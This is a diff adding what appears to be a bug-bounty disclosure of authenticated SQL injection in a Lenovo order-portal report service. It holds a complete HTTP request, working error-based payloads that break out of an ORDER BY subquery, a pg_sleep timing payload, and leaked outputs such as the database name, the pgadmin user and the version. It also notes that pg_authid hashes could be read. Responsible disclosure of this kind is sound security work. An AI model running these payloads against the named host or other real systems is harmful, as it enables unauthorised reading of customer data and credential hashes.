@@ -1,0 +1,51 @@
+Summary
+The OVP "Custom Report / Report Template" backend (order-portal-report-row service on ovp-row.lenovo.com) is vulnerable to authenticated error-based SQL injection through the JSON parameter sort.direction on:
+
+POST /api-prod/order-portal-report-row/v1.0/sales/custom/template/pagelist
+
+The sort.direction value is concatenated directly into a PostgreSQL ORDER BY clause without sanitization or allowlisting. The clause sits inside a UNION query wrapped in a pagination subquery: (… UNION … ORDER BY report_no <direction>) sub LIMIT ? OFFSET ?. By supplying a valid sort column (report_no) and breaking out of the subquery, an attacker injects an arbitrary scalar sub-SELECT into LIMIT and forces PostgreSQL to surface query results inside verbose error messages (invalid input syntax for type integer: <value>), allowing direct read-out of database metadata and arbitrary database contents.
+
+Confirmed with built-in metadata functions only — no business data/PII extracted:
+
+DBMS: PostgreSQL 16.8 (aarch64)
+Current database: ovp_row
+Current/session user: pgadmin
+Steps To Reproduce
+Log in to OVP and open Report → Report Template (https://ovp.lenovo.com/ovp/templatelist) to get a valid session + X-SOC-OWB-TOKEN.
+Send the request below, replacing <TOKEN>. Only sort.direction changes between steps.
+Baseline (succeeds):
+
+POST /api-prod/order-portal-report-row/v1.0/sales/custom/template/pagelist HTTP/2
+Host: ovp-row.lenovo.com
+Content-Type: application/json
+Accept: application/json
+X-SOC-OWB-TOKEN: <TOKEN>
+X-SOC-OWB-IDENTITY-TYPE: EC02
+X-SOC-OWB-LANGUAGE-TYPE: en-US
+X-Time-Zone: GMT+01:00
+Origin: https://ovp.lenovo.com
+
+{"current":1,"size":1,"sort":{"field":"report_no","direction":"asc) sub LIMIT 1--"}}
+→ {"success":true,"data":{"records":[...]}}
+
+3. Leak database name — set direction to:
+asc) sub LIMIT (SELECT CAST((SELECT current_database()) AS int))--
+→ ERROR: invalid input syntax for type integer: ovp_row
+
+4. Leak DB user — direction:
+asc) sub LIMIT (SELECT CAST((SELECT current_user) AS int))--
+→ ERROR: invalid input syntax for type integer: pgadmin
+
+5. Leak version — direction:
+asc) sub LIMIT (SELECT CAST((SELECT version()) AS int))--
+→ ERROR: invalid input syntax for type integer: PostgreSQL 16.8 on aarch64-...
+
+Any sub-SELECT can replace these (e.g. SELECT string_agg(table_name,',') FROM information_schema.tables) to read arbitrary data through the same error channel. Time-based confirmation: asc) sub LIMIT (SELECT 1 FROM pg_sleep(6))-- delays ~6s; negative control (current_database()='ovp_row_nope') returns immediately.
+
+Impact
+Authenticated error-based (and time-based) SQL injection allowing arbitrary SELECT execution against the ovp_row PostgreSQL DB with results read directly from error responses.
+
+Full read access to the order/report database (orders, customer/account info, report definitions, any readable schema/table).
+Connected as pgadmin — high-privilege/admin role → enumeration of all schemas, roles, and credential hashes (pg_authid), with potential file read/write or command execution if superuser + extensions are present.
+Distinct from the previously reported OVP injection: different service (order-portal-report-row), database (ovp_row vs commercial_prod), and DB user (pgadmin vs a_appconnect).
+Severity: Critical.
